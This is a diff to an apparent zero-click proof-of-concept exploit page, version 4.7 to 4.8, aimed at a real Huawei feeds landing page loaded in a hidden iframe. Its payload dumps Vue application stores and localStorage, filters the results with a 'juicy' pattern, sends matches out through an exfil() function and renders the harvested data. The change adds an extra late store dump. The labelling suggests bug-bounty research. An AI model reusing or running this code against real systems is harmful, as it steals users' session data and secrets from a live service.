@@ -13,7 +13,7 @@ body{background:#fff;text-align:center;padding-top:40vh;color:#bbb;font-size:14p
 </style>
 </head>
 <body>
-<div id="ver">POC v4.7 单页零click</div>
+<div id="ver">POC v4.8 单页零click</div>
 <div id="st">初始化…</div>
 <!-- 隐藏iframe预热：victim响应预取+renderer孵化（原始100%形态核心） -->
 <iframe src="https://feeds-drcn.cloud.huawei.com.cn/landingpage/latest?docid=10510741022426&to_app=hwbrowser&dy_scenario=topicinside&tn=b4c9d0f693f3ba63af5db762e9a4ca88972e7d76d1f1db230d8df3dffdbe2d67&channel=-1&ctype=news&cpid=666&r=CN&pageType=26&share_to=link" style="width:1px;height:1px;opacity:0.05"></iframe>
@@ -38,7 +38,7 @@ var TARGET = 'https://feeds-drcn.cloud.huawei.com.cn/landingpage/latest?docid=10
 function WIN_PAYLOAD() {
   if (window.__P3_DONE) { return; }
   window.__P3_DONE = 1;
-  var R = { proof: 'P3@' + 'v4.7' + ' ' + location.href };
+  var R = { proof: 'P3@' + 'v4.8' + ' ' + location.href };
   try {
     var prev = localStorage.getItem('p3r');
     if (prev) { R.prev = prev.substring(0, 150); }
@@ -78,7 +78,7 @@ function WIN_PAYLOAD() {
       if (s.length > 60 && JUICY.test(s) && !window.__P3_X) {
         window.__P3_X = 1;
         exfil('x_' + id, line);
-        try { alert('[H-016 P3-EXFIL v4.7] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
+        try { alert('[H-016 P3-EXFIL v4.8] ' + id + '\n' + line.substring(0, 700)); } catch (e) { }
       } else {
         R['spy_' + id] = line;
       }
@@ -104,7 +104,7 @@ function WIN_PAYLOAD() {
       var s = String(line || '');
       if (s.length > 40 && JUICY.test(s)) {
         exfil('x_' + tag, s);
-        try { alert('[H-016 P3-EXFIL v4.7] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
+        try { alert('[H-016 P3-EXFIL v4.8] ' + tag + '\n' + s.substring(0, 700)); } catch (e) { }
       } else {
         R[tag] = s.substring(0, 500);
       }
@@ -210,12 +210,14 @@ function WIN_PAYLOAD() {
     } catch (e) { found.err = String(e); }
     return found;
   }
-  juicyCheck('vuestores', JSON.stringify(dumpVueStores()));
+  juicyCheck('vuestores_early', JSON.stringify(dumpVueStores()));
   function fullDump() {
     return JSON.stringify(R, null, 1);
   }
   function writeDump() {
     try {
+      var vs2 = dumpVueStores();
+      juicyCheck('vuestores', JSON.stringify(vs2));
       var dump = fullDump();
       try { localStorage.setItem('p3r', dump.substring(0, 1600)); } catch (e8) { }
       var safe = dump.replace(/&/g, '&amp;').replace(/</g, '&lt;');
@@ -223,7 +225,7 @@ function WIN_PAYLOAD() {
       document.write('<!DOCTYPE html><html><head><meta charset="utf-8"><title>P3-DUMP</title>' +
         '<style>body{background:#111;color:#0f0;font:12px/1.6 monospace;padding:10px;word-break:break-all;white-space:pre-wrap}' +
         '#h{color:#ff0;font-weight:bold;font-size:14px;margin-bottom:8px}</style></head><body>' +
-        '<div id="h">[H-016 P3-DUMP v4.7] ' + location.href + '</div>' + safe + '</body></html>');
+        '<div id="h">[H-016 P3-DUMP v4.8] ' + location.href + '</div>' + safe + '</body></html>');
       document.close();
     } catch (e) { }
   }
